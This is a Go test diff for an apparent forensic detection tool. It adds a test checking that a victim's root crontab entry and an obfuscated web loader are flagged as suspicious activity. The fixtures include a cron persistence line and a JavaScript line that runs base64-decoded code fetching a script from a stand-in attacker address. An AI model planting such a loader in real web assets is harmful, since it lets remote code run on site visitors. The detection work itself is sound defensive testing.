@@ -130,7 +130,8 @@ func TestBuildKnowsTools(t *testing.T) {
 				p := parseScript(tt.file, tt.text)
 				script = &p
 			}
-			s.fill(readFile(tt.file, tt.text, script, tables.Formats), tables)
+			read := readFile(tt.file, tt.text, script, tables)
+			s.fill(&read, tables)
 			var known, matches []string
 			for _, tool := range s.Known {
 				known = append(known, tool.Name)
@@ -512,6 +513,44 @@ func TestBuildReadsEncodedPayloads(t *testing.T) {
 	}
 	if s := steps["plain.ps1"]; len(s.Activities) != 0 || !slices.Equal(s.Tools, []string{"get-date"}) {
 		t.Errorf("plain.ps1 = %+v, want it untouched", s)
+	}
+}
+
+// What a worker leaves on a victim is read by the path of its file: a line of
+// a crontab is a schedule only there, and a script that a loader decodes with
+// atob is searched for activities and indicators with the rest.
+func TestBuildReadsVictimFiles(t *testing.T) {
+	loaded := base64.StdEncoding.EncodeToString([]byte("fetch('https://203.0.113.9/c.js').then(r => r.text())"))
+	files := []evidence.File{
+		{Path: "var/spool/cron/crontabs/root", Role: evidence.Other},
+		{Path: "tmp/crontab.txt", Role: evidence.Output},
+		{Path: "srv/www/js/app.js", Role: evidence.Other},
+	}
+	texts := map[string]string{
+		"var/spool/cron/crontabs/root": "*/5 * * * * $HOME/u.sh\n",
+		"tmp/crontab.txt":              "*/5 * * * * $HOME/u.sh\n",
+		"srv/www/js/app.js":            "var a = 1;\nnew Function(atob(\"" + loaded + "\"))();\n",
+	}
+	steps := map[string]Step{}
+	for _, s := range Build(files, texts, loadTables(t)).Steps {
+		steps[s.File.Path] = s
+	}
+	if got := steps["var/spool/cron/crontabs/root"].Activities; len(got) != 1 || got[0].Name != "CronTableEntry" {
+		t.Errorf("the crontab shows %+v, want CronTableEntry", got)
+	}
+	if got := steps["tmp/crontab.txt"].Activities; len(got) != 0 {
+		t.Errorf("a listing of a crontab shows %+v, want nothing", got)
+	}
+	js := steps["srv/www/js/app.js"]
+	if len(js.Activities) != 1 || js.Activities[0].Name != "EncodedScriptLoader" {
+		t.Errorf("the loader shows %+v, want EncodedScriptLoader", js.Activities)
+	}
+	found := false
+	for _, m := range js.Matches {
+		found = found || strings.Contains(m.Value, "203.0.113.9")
+	}
+	if !found {
+		t.Errorf("the loader's indicators = %+v, want the address in what it decodes", js.Matches)
 	}
 }
 
